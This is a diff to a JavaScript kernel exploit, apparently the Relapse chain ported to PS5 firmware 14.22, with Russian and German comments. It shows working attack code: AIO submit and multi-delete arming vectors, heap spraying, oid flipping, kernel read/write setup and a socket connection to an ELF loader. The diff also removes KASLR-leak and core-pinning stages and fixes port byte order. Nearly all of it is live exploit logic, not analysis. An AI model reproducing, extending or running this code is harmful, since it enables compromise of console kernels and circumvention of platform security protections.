@@ -1,3 +1,4 @@
+// Copyright KernelKatio
 // relapse1422.js — kernel-стадия Relapse, портированная на PS5 firmware 14.22.
 //
 // ЭТАЛОН: recon/_src/relapse/m2k7m_Relapse-Exploit (Relapse, 7.00–13.60).
@@ -23,6 +24,10 @@
 //     (проверено grep'ом по src/relapse_exploit.js). Вектор waiter count*0x38 —
 //     основной и уже реализован. Отдельный вариант через MULTI_DELETE тоже
 //     написан (armViaMultiDelete) на случай, если wait-вектор закроют.
+//
+// ЧЕСТНО (14.22): oid-координаты (oid.a/b/c, kind/arg1-Offsets) sind aus 13.60
+// ABGELEITETE HYPOTHESEN, nicht auf 14.22 verifiziert. Ohne externen R/W-Anker wird
+// der oid-Scan daher uebersprungen statt blind geflippt.
 //
 // Интерфейс (как в оригинале):
 //   export async function runKernelExploit(p, chain, log)
@@ -58,7 +63,6 @@ const SYS = {
 	CPUSET_GETAFFINITY: 0x1E7,
 	CPUSET_SETAFFINITY: 0x1E8,
 	PIPE2: 0x2AF,
-	MPROTECT: 0x4A,
 };
 const AIO_CMD_READ = 1;
 const RET_SLOT = 184;           // смещение ret в author-record ответа routing socket
@@ -250,9 +254,12 @@ class KernelExploit1422 {
 				last = await fn();
 				detail = typeof last === "object" && last ? JSON.stringify(last) : String(last);
 			} catch (e) {
-				this.fail(String((e && e.message) || e));
-				table.push({ n, name, status: "FAIL", detail: String((e && e.message) || e), ms: Date.now() - t });
-				return { kbase: this.kbase, done: false, stage: n, error: String((e && e.message) || e), stages: table };
+				const msg = String((e && e.message) || e);
+				const blocked = (e instanceof BlockedError) || (e && e.name === "BlockedError");
+				if (blocked) this.log(`${this.current}: BLOCKED — ${msg}`);
+				else this.fail(msg);
+				table.push({ n, name, status: blocked ? "BLOCKED" : "FAIL", detail: msg, ms: Date.now() - t });
+				return { kbase: this.kbase, done: false, stage: n, status: blocked ? "BLOCKED" : "FAIL", error: msg, stages: table };
 			}
 			const status = this.stageStatus || "OK";
 			table.push({ n, name, status, detail: detail.slice(0, 120), ms: Date.now() - t });
@@ -271,148 +278,16 @@ class KernelExploit1422 {
 	// Вместо одной базы строим СПИСОК кандидатов по сетке KASLR PS5 (0x200000):
 	// база-предсказание и ±N страниц. Подтверждение allproc вынесено в STAGE 4,
 	// где R/W уже поднят.
-	async leakKernelBase() {
-		const kaslr = this.off.kaslr;
-		if (!kaslr) throw new Error("offsets.kaslr отсутствует");
-		if (kaslr.mode !== "rtmsg2") throw new Error("неизвестный режим KASLR: " + kaslr.mode);
-		if (!this.p || typeof this.p.read8 !== "function")
-			throw new BlockedError("userland-доступ к памяти процесса не подключён (p.read8) — нужен userland-примитив/leakval от моста");
-
-		let reply;
-		try {
-			reply = await this.routingSocketReply();
-		} catch (e) {
-			if (e instanceof BlockedError) throw e;
-			throw new BlockedError("routing socket недоступен: " + ((e && e.message) || e));
-		}
-		if (!reply) throw new BlockedError("routing socket не дал ответа (gated/закрыт) — KASLR не утёк; нужен syscall-backend (chain.rtmsg2)");
-		const author = this.findAuthorRecord(reply);
-		if (author === null || author === undefined) throw new Error("в ответе нет author-record");
-		const ret = this.readU64(reply, author + RET_SLOT);
-		this.log(`  author+${RET_SLOT} ret = 0x${ret.toString(16)}`);
-
-		const predict = I64.of(kaslr.retStatic);
-		const page = 0x200000;                                  // шаг KASLR на PS5
-		const pages = this.options.kaslrPages || 8;
-		const base0 = new I64((ret.low - predict.low) >>> 0, ret.hi);
-		const window = kaslr.window;
-		const cands = [base0];
-		// push(delta) сдвигает КАНДИДАТА базы; retStatic = predict - delta
-		const push = (delta) => {
-			const low = (base0.low + delta) >>> 0;
-			if (!cands.some((c) => c.low === low && c.hi === base0.hi)) cands.push(new I64(low, base0.hi));
-		};
-		// гипотеза 1: ошибка retStatic кратна странице KASLR (0x200000)
-		for (let k = 1; k <= pages; k++) { push(-k * page); push(k * page); }
-		// гипотеза 2: retStatic смещён внутри известного окна (шаг 0x1000) —
-		// именно этот перебор может набрать >=3 кандидатов и включить self-DoS guard
-		if (window) {
-			const half = Math.floor((window.hi - window.lo) / 2);
-			for (let d = 0x1000; d <= half; d += 0x1000) { push(-d); push(d); }
-		}
-		this.kbaseCandidates = cands;
-		this.candIndex = 0;
-		this.kbase = this.kbaseCandidates[0];
-		this.log(`  [KASLR] сетка 0x${page.toString(16)}: кандидатов ${this.kbaseCandidates.length}` +
-			` (первый 0x${this.kbase.toString(16)}, последний 0x${this.kbaseCandidates[this.kbaseCandidates.length - 1].toString(16)})`);
-		this.log(`  [KASLR] проверка allproc отложена до STAGE 4 (до поднятия R/W читать ядро нельзя)`);
-		return `кандидатов ${this.kbaseCandidates.length}, выбран 0x${this.kbase.toString(16)}`;
-	}
 
 	// ------------------------------------------------- STAGE 4: проверка базы
 	// Подтверждаем kbase чтением allproc через УЖЕ поднятый R/W. Перебираем
 	// кандидатов по одному; серия из 3 «мусорных» чтений останавливает перебор
 	// (self-DoS guard), чтобы не зависнуть на консоли.
-	async verifyKbaseStage() {
-		if (!this.rw) throw new BlockedError("kernel R/W не поднят — проверить базу нечем (STAGE 4 без R/W невозможен)");
-		const total = this.kbaseCandidates.length;
-		const maxGarbage = this.options.kaslrMaxMisses || 3;
-		const budgetMs = this.options.kaslrBudgetMs || 2000;
-		const t0 = Date.now();
-		let garbage = 0, checked = 0;
-		for (let i = this.candIndex; i < total; i++) {
-			if (Date.now() - t0 > budgetMs) { this.log(`  [verify] бюджет ${budgetMs} мс исчерпан после ${checked} кандидатов`); break; }
-			this.kbase = this.kbaseCandidates[i];
-			this.candIndex = i;
-			checked++;
-			this.log(`  [verify] кандидат ${i + 1}/${total}: база 0x${this.kbase.toString(16)}`);
-			const v = await this.probeKbaseArmed();
-			if (v === "ok") {
-				this.discovered.kbase = this.kbase.toString(16);
-				this.log(`  [verify] allproc подтвердила базу 0x${this.kbase.toString(16)} (кандидат ${i + 1}/${total})`);
-				return `kbase подтверждена (кандидат ${i + 1}/${total})`;
-			}
-			if (v === "garbage") garbage++;
-			if (garbage >= maxGarbage) {
-				this.log(`  [verify] STOP: ${garbage} мусорных чтений allproc подряд — self-DoS guard`);
-				break;
-			}
-		}
-		this.kbase = null;
-		this.log(`  KASLR not found in window (проверено ${checked} из ${total}, мусорных ${garbage}, ${Date.now() - t0} мс)`);
-		throw new Error(`KASLR not found in window — база не подтверждена после ${checked} кандидатов`);
-	}
 
 	// ok / garbage (прочитали, но не похоже на ядро) / unreadable (исключение)
-	async probeKbaseArmed() {
-		try {
-			const allproc = this.kaddr(this.off.allproc);
-			for (const o of [0x0, 0x8, 0x10]) {
-				const head = (await this.kread8(allproc.add32(o))).value;
-				if (this.isKernelPointer(head)) return "ok";
-			}
-			const kd = (await this.kread32(this.kaddr(this.off.kernelData))).value | 0;
-			if (kd !== 0 && kd !== -1) return "ok";
-			return "garbage";
-		} catch (e) {
-			if (e instanceof BlockedError) throw e;
-			return "unreadable";
-		}
-	}
 
-	async routingSocketReply() {
-		// В браузере PS5 routing socket доступен через syscall-обёртку пользователя
-		// (в оригинале — тот же путь). Если примитива нет — честно сообщаем.
-		if (this.chain && typeof this.chain.rtmsg2 === "function") {
-			const reply = await this.chain.rtmsg2();
-			if (!reply) return null;
-			return this.copyIntoProcess(reply);
-		}
-		if (this.options.rtmsgReply) return this.copyIntoProcess(this.options.rtmsgReply);
-		this.degraded("chain.rtmsg2 отсутствует; KASLR-ответ можно передать через options.rtmsgReply");
-		return null;
-	}
-	copyIntoProcess(bytes) {
-		const src = bytes instanceof Uint8Array ? bytes : new Uint8Array(bytes);
-		const buf = this.alloc(src.length + 16);
-		for (let i = 0; i < src.length; i++) this.writeU8(buf, i, src[i]);
-		this.replyLen = src.length;
-		return buf;
-	}
-	findAuthorRecord(replyPtr) {
-		// sockaddr_rtmsg2author лежит в конце сообщения; ищем маркер rtm_type==RTM_GET(4)
-		// и отдаём начало записи. Дополнительно допускаем позицию len-RET_SLOT-16.
-		for (let i = 0; i + 8 < this.replyLen; i += 4) {
-			if (this.readU8(replyPtr, i) === 0x04 && this.readU8(replyPtr, i + 1) === 0x00) return i;
-		}
-		return this.replyLen > RET_SLOT + 8 ? this.replyLen - RET_SLOT - 16 : null;
-	}
 
 	// --------------------------------------------- STAGE 2: affinity
-	async pinToSingleCore() {
-		const cur = this.alloc(0x10);
-		const id = new I64(0xffffffff, 0xffffffff);
-		await this.sysInt(SYS.CPUSET_GETAFFINITY, 3, 1, id, 0x10, cur);
-		const allowed = this.readU32(cur, 0) >>> 0;
-		let core = -1;
-		for (let c = 0; c < 16 && core < 0; c++) if (allowed & (1 << c)) core = c;
-		if (core < 0) throw new Error("нет разрешённых ядер в маске 0x" + allowed.toString(16));
-		const mask = this.alloc(0x10);
-		this.writeU8(mask, (core >> 3) & 0xf, 1 << (core & 7));
-		await this.sysInt(SYS.CPUSET_SETAFFINITY, 3, 1, id, 0x10, mask);
-		this.allowedMask = allowed;
-		return `core ${core} (маска 0x${allowed.toString(16)})`;
-	}
 
 	// ------------------------------------- STAGE 3: первое kernel R/W
 	// ------------------------- генератор КАНДИДАТОВ oid.a/b/c для 14.22
@@ -724,8 +599,14 @@ class KernelExploit1422 {
 		//    oid не сканируем (для скана нужен R/W), а ВЫЧИСЛЯЕМ кандидатов из 13.60 + дельт.
 		let oid = this.off.oid;
 		if (!oid) {
-			oid = await this.findOid();
-			if (!oid) this.degraded("oid-кандидаты не подтвердились — oid-флип невозможен");
+			// findOid liest/flippt kind ueber this.rw (kwrite32 -> requireRw): ohne Primitive
+			// ist das zirkulaer - nie blind flippen.
+			if (this.rw) {
+				oid = await this.findOid();
+				if (!oid) this.degraded("oid-кандидаты не подтвердились — oid-флип невозможен");
+			} else {
+				this.log("  [arm] oid unbekannt und kein R/W -> oid-Scan/Flip uebersprungen (zirkulaer)");
+			}
 		} else {
 			this.log(`  [arm] oid уже задан из офсет-пакета: a.base=0x${Number(oid.a.base).toString(16)}`);
 		}
@@ -1125,7 +1006,12 @@ class KernelExploit1422 {
 		const ip = String(this.options.elfldrIp || "127.0.0.1").split(".").map((x) => Number(x) & 0xff);
 		// sockaddr_in FreeBSD: [0]=sin_len(16), [1]=AF_INET(2), [2..3]=port BE, [4..7]=ip
 		const sa = this.p.malloc(16);
-		this.writeU32(sa, 0, (16 | (2 << 8) | (port << 16)) >>> 0);
+		// sin_port ist NETWORK byte order: 9021 = 0x233D -> Bytes 0x23,0x3D.
+		// Ein Host-Order-u32-Store ergaebe 0x3D23 = 15651 (elfldr-Verbindung scheitert).
+		this.writeU8(sa, 0, 16);
+		this.writeU8(sa, 1, 2);
+		this.writeU8(sa, 2, (port >> 8) & 0xff);
+		this.writeU8(sa, 3, port & 0xff);
 		this.writeU32(sa, 4, (ip[0] | (ip[1] << 8) | (ip[2] << 16) | (ip[3] << 24)) >>> 0);
 		const retries = this.options.elfldrRetries ?? 40;
 		let fd = -1;
@@ -1243,6 +1129,7 @@ export async function armViaWaiterVector(kx, oid) {
 	// (aio_submit_cmd, handler RVA 0x3b2060, строка "_aio_submit_cmd" @0x1379d6c),
 	// аргументы: (cmd, request, count, prio, idOut), count берётся из arg2 с гейтом 1..0x80.
 	let submitted = 0;
+	const armedIds = [];
 	for (let i = 0; i < T.waiters; i++) {
 		const req = kx.alloc(requestSize || 0x40);
 		let rv = await kx.sysInt(SYS.AIO_SUBMIT_CMD, AIO_CMD_READ, req, 1, 3, ids.add32(i * 4));
@@ -1251,7 +1138,7 @@ export async function armViaWaiterVector(kx, oid) {
 			rv = await kx.sysInt(SYS.AIO_SUBMIT, -1, 1, req, ids.add32(i * 4));
 			if (rv === 0) kx.log(`  [waiter] submit#${i}: сработал fallback aio_submit(661)`);
 		}
-		if (rv === 0) submitted++;
+		if (rv === 0) { submitted++; armedIds.push(kx.readU32(ids, i * 4)); }
 		else if (i < 3) kx.log(`  [waiter] submit#${i} rv=${rv}`);
 	}
 	if (!submitted) kx.log("  [waiter] ВНИМАНИЕ: ни одна заявка не принята (aio_submit_cmd=669 и aio_submit=661 оба отвергнуты)");
@@ -1266,7 +1153,7 @@ export async function armViaWaiterVector(kx, oid) {
 		kx.writeU32(spray, i * waiterSize, 0x41414141);
 		kx.writeU32(spray, i * waiterSize + 4, 0x42424242);
 	}
-	kx.armedGroups.push(Array.from({ length: T.waiters }, (_, i) => i));
+	if (submitted) kx.armedGroups.push(armedIds);   // echte Kernel-AIO-IDs, nicht 0..N-1
 	kx.log(`  [waiter] группа вооружена: ${T.waiters} заявок, spray ${sprayLen} байт`);
 	if (oid) {
 		try {
@@ -1295,7 +1182,12 @@ export async function armViaMultiDelete(kx, oid) {
 	const del = await kx.sysInt(SYS.AIO_MULTI_DELETE, ids, submitted, 0);
 	const poll = await kx.sysInt(SYS.AIO_MULTI_POLL, ids, submitted, kx.alloc(submitted * 8));
 	kx.log(`  [multidelete] submitted=${submitted} delete_rv=${del} poll_rv=${poll}`);
-	if (del === 0) { kx.armedGroups.push(Array.from({ length: submitted }, (_, i) => i)); return true; }
+	if (del === 0) {
+		const armed = [];
+		for (let k = 0; k < submitted; k++) armed.push(kx.readU32(ids, k * 4));
+		kx.armedGroups.push(armed);   // echte Kernel-AIO-IDs
+		return true;
+	}
 	kx.log("  [multidelete] delete отвергнут ядром");
 	return false;
 }
